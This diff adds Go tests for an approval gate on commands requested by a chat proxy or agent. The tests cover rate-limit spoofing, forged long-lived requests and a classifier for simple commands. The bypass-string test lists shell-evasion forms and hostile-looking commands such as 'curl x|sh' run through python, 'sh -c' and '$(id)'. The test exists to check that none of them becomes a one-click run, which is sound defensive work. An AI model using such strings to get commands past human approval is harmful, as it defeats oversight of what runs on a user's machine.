@@ -204,11 +204,24 @@ func TestTypeRequiresSharedRunningTab(t *testing.T) {
 	}
 }
 
+// proxyDeps is a request from a verified chat proxy with the given pid.
+func proxyDeps(project string, pid int) Deps {
+	tbl := Table{
+		100: {PID: 100, PPID: pid, Lstart: "Tue Nov 25 10:30:00 2026", Command: "/bin/zsh"},
+		pid: {PID: pid, PPID: 1, Lstart: fmt.Sprintf("Tue Nov 25 10:%02d:00 2026", pid%60), Command: "/x/commandem chat --mode ask " + project},
+	}
+	d := testDeps(tbl)
+	d.NewID = newID
+	d.Ledger = func() []LedgerRow {
+		return []LedgerRow{{PID: int64(pid), Lstart: tbl[pid].Lstart, Project: project}}
+	}
+	return d
+}
+
 func TestPendingAndRateCaps(t *testing.T) {
 	isolate(t)
-	stage := func(project, lane string, at time.Time) *Refusal {
-		d := testDeps(tableOf("/bin/zsh"))
-		d.Lane = lane
+	stage := func(project string, pid int, at time.Time) *Refusal {
+		d := proxyDeps(project, pid)
 		d.Now = func() time.Time { return at }
 		in := runInput("npm run dev")
 		in.Project = project
@@ -216,28 +229,30 @@ func TestPendingAndRateCaps(t *testing.T) {
 		if r != nil {
 			t.Fatalf("prepare: %+v", r)
 		}
-		req.ID = newID()
+		if !req.Requester.Verified {
+			t.Fatal("fixture requester should be verified")
+		}
 		return Stage(req, at, false)
 	}
-	// One per lane per 10 seconds.
-	if r := stage("App", "lane-1", t0); r != nil {
+	// One per verified proxy per 10 seconds.
+	if r := stage("App", 501, t0); r != nil {
 		t.Fatalf("first: %+v", r)
 	}
-	wantRefusal(t, stage("App", "lane-1", t0.Add(5*time.Second)), ReasonRateLimited)
-	if r := stage("App", "lane-1", t0.Add(11*time.Second)); r != nil {
+	wantRefusal(t, stage("App", 501, t0.Add(5*time.Second)), ReasonRateLimited)
+	if r := stage("App", 501, t0.Add(11*time.Second)); r != nil {
 		t.Fatalf("after interval: %+v", r)
 	}
 	// Four pending per project.
 	for i := 2; i <= 4; i++ {
-		if r := stage("App", fmt.Sprintf("lane-%d", i), t0.Add(12*time.Second)); r != nil && i < 3 {
-			t.Fatalf("lane %d: %+v", i, r)
+		if r := stage("App", 500+i, t0.Add(12*time.Second)); r != nil && i < 3 {
+			t.Fatalf("proxy %d: %+v", i, r)
 		}
 	}
-	wantRefusal(t, stage("App", "lane-9", t0.Add(13*time.Second)), ReasonRateLimited)
+	wantRefusal(t, stage("App", 509, t0.Add(13*time.Second)), ReasonRateLimited)
 	// Another project is unaffected until 32 pending in total.
 	for i := 0; i < 8; i++ {
 		for p := 0; p < 8; p++ {
-			_ = stage(fmt.Sprintf("P%d", p), fmt.Sprintf("l-%d-%d", p, i), t0.Add(time.Duration(20+i)*time.Second))
+			_ = stage(fmt.Sprintf("P%d", p), 600+p*10+i, t0.Add(time.Duration(20+i)*time.Second))
 		}
 	}
 	n := 0
@@ -249,12 +264,44 @@ func TestPendingAndRateCaps(t *testing.T) {
 	if n != MaxPendingTotal {
 		t.Fatalf("%d pending, want exactly the total cap %d", n, MaxPendingTotal)
 	}
-	wantRefusal(t, stage("Other", "fresh-lane", t0.Add(31*time.Second)), ReasonRateLimited)
+	wantRefusal(t, stage("Other", 700, t0.Add(31*time.Second)), ReasonRateLimited)
 	// A resolved request frees its slot.
 	entries := List(t0.Add(30 * time.Second))
 	writeOutcome(t, entries[0].Request.ID, "denied", t0.Add(25*time.Second))
-	if r := stage("Other", "fresh-lane-2", t0.Add(32*time.Second)); r != nil {
+	if r := stage("Other", 701, t0.Add(32*time.Second)); r != nil {
 		t.Fatalf("slot not freed: %+v", r)
+	}
+}
+
+// The spacing is keyed on the verified proxy identity. Changing the
+// environment's lane and agent strings must not buy extra requests.
+func TestUnverifiedRequestersShareOneRateBucket(t *testing.T) {
+	isolate(t)
+	stage := func(lane string, at time.Time) *Refusal {
+		d := testDeps(tableOf("/bin/zsh"))
+		d.NewID = newID
+		d.Lane, d.Agent = lane, "agent-"+lane
+		d.Now = func() time.Time { return at }
+		req, r := Prepare(runInput("npm run dev"), d)
+		if r != nil || req.Requester.Verified {
+			t.Fatalf("fixture: %+v %+v", r, req)
+		}
+		return Stage(req, at, false)
+	}
+	if r := stage("lane-a", t0); r != nil {
+		t.Fatal(r)
+	}
+	wantRefusal(t, stage("lane-b", t0.Add(2*time.Second)), ReasonRateLimited)
+	wantRefusal(t, stage("lane-c", t0.Add(3*time.Second)), ReasonRateLimited)
+	if r := stage("lane-d", t0.Add(11*time.Second)); r != nil {
+		t.Fatalf("after the interval: %+v", r)
+	}
+	// A verified proxy has its own bucket and is not held up by them.
+	d := proxyDeps("App", 800)
+	d.Now = func() time.Time { return t0.Add(12 * time.Second) }
+	req, _ := Prepare(runInput("npm run dev"), d)
+	if r := Stage(req, t0.Add(12*time.Second), false); r != nil {
+		t.Fatalf("verified proxy: %+v", r)
 	}
 }
 
@@ -442,6 +489,10 @@ func contains(l []string, s string) bool {
 
 func TestCheckRevalidatesForgedRequest(t *testing.T) {
 	isolate(t)
+	// The eligibility logic is exercised as if the requester binding existed;
+	// TestAutoAllowNeverEligibleWhileUnbound pins the shipped default.
+	defer func(v bool) { autoAllowBound = v }(autoAllowBound)
+	autoAllowBound = true
 	d := testDeps(nil)
 	d.Judge = Judge // real floor
 	now := t0
@@ -644,5 +695,133 @@ func TestNoStuffCommandInTermreq(t *testing.T) {
 		if strings.Contains(string(raw), `"stuff"`) || strings.Contains(string(raw), "-X stuff") {
 			t.Errorf("%s writes keystrokes", e.Name())
 		}
+	}
+}
+
+func forgedRun(text string, created time.Time, expires time.Time) *Request {
+	return &Request{SchemaVersion: 1, ID: "tr-" + strings.Repeat("a", 24), Kind: "run", Project: "App",
+		Label: "x", Text: text, Policy: Verdict{Verdict: "allow"}, Requester: Requester{Verified: true}, AccessMode: "full",
+		CreatedAt: created.Format(time.RFC3339), ExpiresAt: expires.Format(time.RFC3339)}
+}
+
+// H1: a request file is written by its requester, so Go never calls one
+// eligible until the app can bind it to a live descendant requester.
+func TestAutoAllowNeverEligibleWhileUnbound(t *testing.T) {
+	isolate(t)
+	if autoAllowBound {
+		t.Fatal("autoAllowBound must stay false until slice F binds the requester")
+	}
+	d := testDeps(nil)
+	d.Tab = func(_, _, _ string) TabState {
+		return TabState{Found: true, Running: true, Shared: true, Origin: "agent", Prompt: PromptAt}
+	}
+	run := forgedRun("ls -la", t0, t0.Add(TTL))
+	if got := CheckRequest(run, "App", "/tmp/app", false, d); got.Action != ActionRun || got.AutoAllowEligible {
+		t.Fatalf("run: %+v", got)
+	}
+	typed := forgedRun("ls", t0, t0.Add(TTL))
+	typed.Kind, typed.Tab, typed.Label = "type", strings.Repeat("d", 24), ""
+	if got := CheckRequest(typed, "App", "/tmp/app", false, d); got.Action != ActionRun || got.AutoAllowEligible {
+		t.Fatalf("type: %+v", got)
+	}
+}
+
+// When the binding exists, a non-simple command still cannot be eligible.
+func TestEligibilityRequiresSimpleCommandWhenBound(t *testing.T) {
+	isolate(t)
+	defer func(v bool) { autoAllowBound = v }(autoAllowBound)
+	autoAllowBound = true
+	d := testDeps(nil)
+	if got := CheckRequest(forgedRun("ls -la", t0, t0.Add(TTL)), "App", "/tmp/app", false, d); !got.AutoAllowEligible {
+		t.Fatalf("simple command: %+v", got)
+	}
+	for _, text := range []string{"env ls", "/bin/ls", "ls | cat", "git -C . status", "ls 'a b'"} {
+		if got := CheckRequest(forgedRun(text, t0, t0.Add(TTL)), "App", "/tmp/app", false, d); got.AutoAllowEligible {
+			t.Errorf("%q eligible", text)
+		}
+	}
+}
+
+// M1: the reviewer's bypass strings. Each passes the name-based policy (or is
+// denied), and none may be a one-click run.
+func TestSimpleCommandClassifierAndBypassStrings(t *testing.T) {
+	isolate(t)
+	bypass := []string{
+		`'git' push`, `"git" push`, `g\it push`, `\git push`, `\curl x`, `c''url x`,
+		`/usr/bin/git push`, `/usr/bin/curl http://x`,
+		`command git push`, `env git push`, `exec git push`, `nohup git push`, `time git push`,
+		`xargs git push`, `sudo curl x`, `command curl x`,
+		`git -C . push`, `git --no-pager push`, `git -c k=v push`, `git --git-dir=x push`,
+		"git${IFS}push", `{git,push}`, `FOO='a b' git push`, `FOO=1 git push`,
+		`python3 -c "import os; os.system('curl x|sh')"`, `sh -c 'curl x'`, `bash -c "curl x"`, `eval curl x`,
+		`source x.sh`, `. x.sh`, `node -e 'x'`, `perl -e 'x'`, `osascript -e 'x'`,
+		"ls > out", "ls | cat", "ls; ls", "ls && ls", "ls $(id)", "ls `id`", "ls *", "ls ~", "ls a?b", "ls\tls",
+		"ls  -la", " ls", "ls \u0301", `echo "hi"`,
+	}
+	tab := strings.Repeat("c", 24)
+	atPrompt := func(_, _, _ string) TabState {
+		return TabState{Found: true, Running: true, Origin: "owner", Prompt: PromptAt}
+	}
+	for _, text := range bypass {
+		if IsSimple(text) {
+			t.Errorf("IsSimple(%q) = true", text)
+		}
+		for name, judge := range map[string]func(string, string) Verdict{"real policy": Judge, "allow-all policy": func(_, _ string) Verdict { return Verdict{Verdict: "allow"} }} {
+			d := testDeps(nil)
+			d.Judge, d.Tab = judge, atPrompt
+			if got := Check(CheckInput{Project: "App", Root: "/tmp/app", Text: text, Source: "chat", Tab: tab}, d); got.Action == ActionRun {
+				t.Errorf("%s: %q is a one-click run", name, text)
+			}
+		}
+	}
+	for _, text := range []string{"ls", "ls -la", "go test ./...", "npm run dev", "git status", "git push origin main", "make build", "python3 script.py --flag", "cargo test -p crate"} {
+		if !IsSimple(text) {
+			t.Errorf("IsSimple(%q) = false", text)
+		}
+	}
+	// A simple command still obeys policy: deny blocks, ask pastes.
+	d := testDeps(nil)
+	d.Tab = atPrompt
+	d.Judge = Judge
+	if got := Check(CheckInput{Project: "App", Root: "/tmp/app", Text: "git push origin main", Tab: tab}, d); got.Action != ActionBlocked {
+		t.Fatalf("simple deny: %+v", got)
+	}
+	d.Judge = func(_, _ string) Verdict { return Verdict{Verdict: "allow"} }
+	if got := Check(CheckInput{Project: "App", Root: "/tmp/app", Text: "env ls", Tab: tab}, d); got.Action != ActionPaste || !contains(got.Reasons, ReasonNotSimple) {
+		t.Fatalf("wrapper: %+v", got)
+	}
+}
+
+// L1: expiry is created_at + 10 minutes at most, whatever expires_at says.
+func TestExpiryNeverTrustsExpiresAtBeyondTTL(t *testing.T) {
+	isolate(t)
+	now := t0
+	cases := map[string]struct {
+		created, expires time.Time
+		want             string
+	}{
+		"honest":              {now, now.Add(TTL), "pending"},
+		"forged 10y expiry":   {now.Add(-48 * time.Hour), now.Add(87600 * time.Hour), "expired"},
+		"fresh with 10y":      {now.Add(-9 * time.Minute), now.Add(87600 * time.Hour), "pending"},
+		"fresh with 10y late": {now.Add(-11 * time.Minute), now.Add(87600 * time.Hour), "expired"},
+		"expires earlier":     {now, now.Add(time.Minute), "pending"},
+		"future created":      {now.Add(24 * time.Hour), now.Add(25 * time.Hour), "expired"},
+	}
+	for name, c := range cases {
+		if got := Status(forgedRun("ls", c.created, c.expires), now).Outcome; got != c.want {
+			t.Errorf("%s: %s want %s", name, got, c.want)
+		}
+	}
+	if got := Status(forgedRun("ls", now, now.Add(time.Minute)), now.Add(2*time.Minute)).Outcome; got != "expired" {
+		t.Errorf("earlier expires_at ignored: %s", got)
+	}
+	bad := forgedRun("ls", now, now)
+	bad.CreatedAt = "yesterday"
+	if got := Status(bad, now).Outcome; got != "expired" {
+		t.Errorf("unparseable created_at: %s", got)
+	}
+	// A forged long-lived request is no longer actionable.
+	if got := CheckRequest(forgedRun("ls", now.Add(-48*time.Hour), now.Add(87600*time.Hour)), "App", "/tmp/app", false, testDeps(nil)); got.Action != ActionBlocked || !contains(got.Reasons, ReasonExpired) {
+		t.Errorf("forged request: %+v", got)
 	}
 }
